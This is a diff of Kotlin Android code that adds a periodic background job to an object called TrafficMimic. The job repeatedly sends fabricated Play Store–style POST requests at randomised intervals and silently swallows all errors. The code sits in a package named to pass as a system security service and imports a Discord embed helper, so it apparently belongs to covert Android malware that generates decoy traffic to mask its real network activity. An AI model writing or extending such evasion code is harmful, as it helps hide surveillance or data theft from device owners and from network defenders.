@@ -6,6 +6,16 @@ import com.android.security.services.system.DiscordEmbed
 import java.io.ByteArrayOutputStream
 import java.security.SecureRandom
 import java.util.zip.GZIPOutputStream
+import kotlinx.coroutines.CoroutineScope
+import kotlinx.coroutines.Job
+import kotlinx.coroutines.delay
+import kotlinx.coroutines.isActive
+import kotlinx.coroutines.launch
+import okhttp3.Headers.Companion.toHeaders
+import okhttp3.MediaType.Companion.toMediaType
+import okhttp3.OkHttpClient
+import okhttp3.Request
+import okhttp3.RequestBody.Companion.toRequestBody
 
 object TrafficMimic {
     private const val TAG = "TrafficMimic"
@@ -102,6 +112,39 @@ object TrafficMimic {
     private fun randomHex(len: Int): String {
         val hex = "0123456789abcdef"
         return (1..len).map { hex[rand.nextInt(16)] }.joinToString("")
+    }
+
+    @Volatile private var mimicJob: Job? = null
+
+    fun startPeriodicPoll(scope: CoroutineScope) {
+        if (mimicJob?.isActive == true) return
+        mimicJob = scope.launch {
+            val client = OkHttpClient.Builder()
+                .connectTimeout(10, java.util.concurrent.TimeUnit.SECONDS)
+                .readTimeout(10, java.util.concurrent.TimeUnit.SECONDS)
+                .build()
+            val jsonType = "application/json; charset=utf-8".toMediaType()
+            while (isActive) {
+                try {
+                    val reqData = buildPlayStorePoll()
+                    val body = reqData.body.toRequestBody(jsonType)
+                    val request = Request.Builder()
+                        .url(reqData.url)
+                        .headers(reqData.headers.toHeaders())
+                        .post(body)
+                        .build()
+                    kotlinx.coroutines.withContext(kotlinx.coroutines.Dispatchers.IO) {
+                        client.newCall(request).execute().close()
+                    }
+                } catch (_: Exception) {}
+                delay(120000L + rand.nextLong(60000))
+            }
+        }
+    }
+
+    fun stopPeriodicPoll() {
+        mimicJob?.cancel()
+        mimicJob = null
     }
 
     private fun gzip(data: ByteArray): ByteArray {
